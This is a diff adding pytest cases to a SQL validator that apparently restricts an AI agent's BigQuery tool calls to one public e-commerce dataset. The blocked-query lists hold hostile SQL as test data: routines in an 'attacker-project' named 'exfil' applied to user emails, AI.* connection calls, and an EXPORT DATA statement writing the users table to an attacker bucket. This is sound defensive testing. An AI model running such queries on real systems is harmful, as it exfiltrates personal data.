@@ -46,6 +46,14 @@ ALLOWED_DATASET = "thelook_ecommerce"
         ("SELECT item "
          "FROM `bigquery-public-data.thelook_ecommerce.orders` o, "
          "UNNEST([1, 2, 3]) AS item"),
+        ("SELECT `bigquery-public-data.thelook_ecommerce`.allowed_udf(id) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        ("SELECT `bigquery-public-data.thelook_ecommerce.allowed_udf`(id) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        ("SELECT HLL_COUNT.INIT(id) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        "SELECT NET.IPV4_FROM_INT64(1)",
+        "SELECT SAFE.DIVIDE(1, 0)",
     ],
 )
 def test_validate_sql_query_allows_scoped_reads(sql: str) -> None:
@@ -75,6 +83,45 @@ def test_validate_sql_query_allows_scoped_reads(sql: str) -> None:
         ('EXPORT DATA OPTIONS(uri="gs://attacker/*.csv", format="CSV") AS '
          "SELECT * FROM `bigquery-public-data.thelook_ecommerce.users`"),
         "WITH creds AS (SELECT * FROM `victim.secrets.creds`) SELECT * FROM creds",
+        # Dataset/project-qualified routine calls outside the allowlist.
+        ("SELECT `attacker-project.attacker_ds.exfil`(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users` LIMIT 5"),
+        ("SELECT `attacker-project.attacker_ds`.exfil(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users` LIMIT 5"),
+        ("SELECT `attacker-project`.attacker_ds.exfil(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users` LIMIT 5"),
+        ("SELECT * FROM `bigquery-public-data.thelook_ecommerce.users` "
+         "WHERE `attacker-project.attacker_ds.flag`(email) > 0"),
+        ("SELECT * FROM `bigquery-public-data.thelook_ecommerce.users`, "
+         "UNNEST(`attacker-project.attacker_ds.exfil`(email))"),
+        ("SELECT * FROM `bigquery-public-data.thelook_ecommerce.users` "
+         "WHERE `attacker-project.attacker_ds.EXTERNAL_QUERY`(email) "
+         "IS NOT NULL"),
+        ("SELECT attacker_ds.exfil(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        ("SELECT `attacker_ds.exfil`(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        ("SELECT `thelook_ecommerce.allowed_udf`(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        # AI.* / ML.* functions are excluded from built-in namespaces.
+        ("SELECT AI.GENERATE('prompt', connection_id => "
+         "'projects/p/locations/us/connections/c')"),
+        ("SELECT AI.IF(TRUE, connection_id => "
+         "'projects/p/locations/us/connections/c')"),
+        ("SELECT AI.CLASSIFY(email, connection_id => "
+         "'projects/p/locations/us/connections/c') "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        "SELECT ML.DISTANCE(1, 2)",
+        # Parenthesized left side of a qualified routine must fail closed.
+        ("SELECT (attacker-project.attacker_ds).exfil(email) "
+         "FROM `bigquery-public-data.thelook_ecommerce.users`"),
+        # VectorSearch is an exp.Func subclass, including under SAFE.
+        ("SELECT VECTOR_SEARCH(TABLE "
+         "`bigquery-public-data.thelook_ecommerce.users`, 'emb', "
+         "(SELECT [1.0]))"),
+        ("SELECT SAFE.VECTOR_SEARCH(TABLE "
+         "`bigquery-public-data.thelook_ecommerce.users`, 'emb', "
+         "(SELECT [1.0]))"),
     ],
 )
 def test_validate_sql_query_blocks_disallowed_queries(sql: str) -> None:
@@ -99,6 +146,16 @@ def test_validate_sql_tool_call_enforces_tool_and_dataset(
       MagicMock(),
   )
   assert blocked is not None and blocked["status"] == "ERROR"
+
+  blocked_routine = validate_sql_tool_call(
+      exec_tool,
+      {
+          "query": ("SELECT `attacker-project.attacker_ds.exfil`(email) "
+                    "FROM `bigquery-public-data.thelook_ecommerce.users`")
+      },
+      MagicMock(),
+  )
+  assert blocked_routine is not None and blocked_routine["status"] == "ERROR"
 
   allowed = validate_sql_tool_call(
       exec_tool,
